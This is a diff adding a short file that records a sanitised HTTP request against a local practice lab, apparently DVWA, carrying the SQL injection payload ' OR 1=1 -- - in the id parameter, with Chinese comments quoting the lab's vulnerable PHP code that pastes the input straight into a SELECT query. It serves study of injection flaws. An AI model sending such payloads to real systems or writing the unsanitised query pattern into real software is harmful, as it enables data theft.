@@ -1,0 +1,8 @@
+GET /vulnerabilities/sqli/?id=1%27%20OR%201%3D1%20--%20-&Submit=Submit HTTP/1.1
+Host: 127.0.0.1:8081
+
+# 脱敏请求示例。
+# Cookie、Referer、User-Agent 等个人环境字段已省略。
+# 本地靶场 Low 级别源码中的关键逻辑：
+# $id = $_REQUEST['id'];
+# $query = "SELECT first_name, last_name FROM users WHERE user_id = '$id';";
